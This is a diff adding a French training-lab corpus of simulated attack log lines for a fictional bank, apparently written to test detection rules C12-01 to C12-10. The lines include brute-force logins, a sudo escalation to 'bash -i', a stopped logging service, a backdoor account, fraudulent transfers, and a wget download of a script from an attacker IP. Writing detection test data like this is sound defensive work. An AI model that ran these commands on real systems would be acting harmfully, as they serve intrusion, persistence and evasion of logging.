@@ -1,0 +1,38 @@
+# CamTrust Bank - TP 12 / TP9.3 : corpus d'attaques simulees (une ligne = un evenement)
+# C12-01 : connexion SSH root depuis Internet
+Dec 24 02:10:01 ubuntu-server sshd[4401]: Accepted password for root from 198.51.100.23 port 51234 ssh2
+# Controle negatif : connexion SSH d'un utilisateur normal (ne doit pas alerter C12-01)
+Dec 24 02:10:05 ubuntu-server sshd[4402]: Accepted password for jkouam from 198.51.100.23 port 51235 ssh2
+# C12-02 : sudo vers un shell interactif
+Dec 24 02:12:00 ubuntu-server sudo: jkouam : TTY=pts/1 ; PWD=/home/jkouam ; USER=root ; COMMAND=/bin/bash -i
+# Controle negatif : sudo d'une commande normale
+Dec 24 02:12:30 ubuntu-server sudo: jkouam : TTY=pts/1 ; PWD=/home/jkouam ; USER=root ; COMMAND=/usr/bin/apt update
+# C12-03 : ajout au groupe sudo
+Dec 24 02:13:00 ubuntu-server usermod[4500]: add 'jkouam' to group 'sudo'
+# C12-04 : arret du service de journalisation
+Dec 24 02:14:00 ubuntu-server systemd[1]: Stopping rsyslog.service - System Logging Service...
+# C12-05 : modification de beneficiaire par API sans validation
+2026-12-24T02:15:10Z cbs-app01 MODIF_BENEFICIAIRE ref=MB990001 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=0 canal=api beneficiaire=CM21-7781 hors_plafond=false validation=aucune
+# C12-06 : virement hors plafond sans validation superviseur
+2026-12-24T02:16:20Z cbs-app01 VIREMENT ref=TX990002 user=jkouam src=198.51.100.23 compte=CM21-0042 montant=8500000 canal=web beneficiaire=CM21-7781 hors_plafond=true validation=aucune
+# C12-10 : 6 echecs VPN puis authentification reussie depuis la meme IP
+2026-12-24T02:20:01Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+2026-12-24T02:20:05Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+2026-12-24T02:20:09Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+2026-12-24T02:20:14Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+2026-12-24T02:20:19Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+2026-12-24T02:20:25Z vpn-gw01 AUTH_FAIL user=mkouam src=198.51.100.23 method=password reason=bad_password
+2026-12-24T02:20:40Z vpn-gw01 AUTH_OK user=mkouam src=198.51.100.23 method=otp session=9c41d2
+# C12-07 (SIG-01) : force brute SSH, 8 echecs depuis 203.0.113.9
+Dec 24 02:30:01 ubuntu-server sshd[4601]: Failed password for operateur from 203.0.113.9 port 42001 ssh2
+Dec 24 02:30:03 ubuntu-server sshd[4602]: Failed password for operateur from 203.0.113.9 port 42002 ssh2
+Dec 24 02:30:06 ubuntu-server sshd[4603]: Failed password for operateur from 203.0.113.9 port 42003 ssh2
+Dec 24 02:30:08 ubuntu-server sshd[4604]: Failed password for operateur from 203.0.113.9 port 42004 ssh2
+Dec 24 02:30:11 ubuntu-server sshd[4605]: Failed password for operateur from 203.0.113.9 port 42005 ssh2
+Dec 24 02:30:13 ubuntu-server sshd[4606]: Failed password for operateur from 203.0.113.9 port 42006 ssh2
+Dec 24 02:30:16 ubuntu-server sshd[4607]: Failed password for operateur from 203.0.113.9 port 42007 ssh2
+Dec 24 02:30:18 ubuntu-server sshd[4608]: Failed password for operateur from 203.0.113.9 port 42008 ssh2
+# C12-08 (SIG-02) : creation d'un compte local UID 1002
+Dec 24 02:35:00 ubuntu-server useradd[4700]: new user: name=maintenance, UID=1002, GID=1002, home=/home/maintenance, shell=/bin/bash, from=none
+# C12-09 (SIG-03) : telechargement d'un outil avec wget
+type=EXECVE msg=audit(1766549720.552:5120): argc=3 a0="wget" a1="-qO" a2="http://198.51.100.23/a.sh"
